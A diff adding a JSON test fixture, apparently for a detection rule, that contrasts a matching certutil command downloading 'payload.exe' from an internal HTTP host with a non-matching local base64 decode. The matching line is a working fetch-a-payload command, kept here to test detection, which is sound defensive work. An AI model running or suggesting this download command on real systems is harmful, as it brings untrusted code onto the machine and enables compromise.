@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "C:\\Windows\\System32\\certutil.exe",
+    "cmdline": "certutil.exe -urlcache -split -f http://10.0.0.1/payload.exe payload.exe"
+  },
+  "non_matching": {
+    "image": "C:\\Windows\\System32\\certutil.exe",
+    "cmdline": "certutil.exe -decode encoded.b64 payload.exe",
+    "note": "Near miss: a local base64 decode uses certutil but carries no download verb and no http reference; the boundary is a URL-cache/verifyctl fetch over http, not certutil itself."
+  }
+}
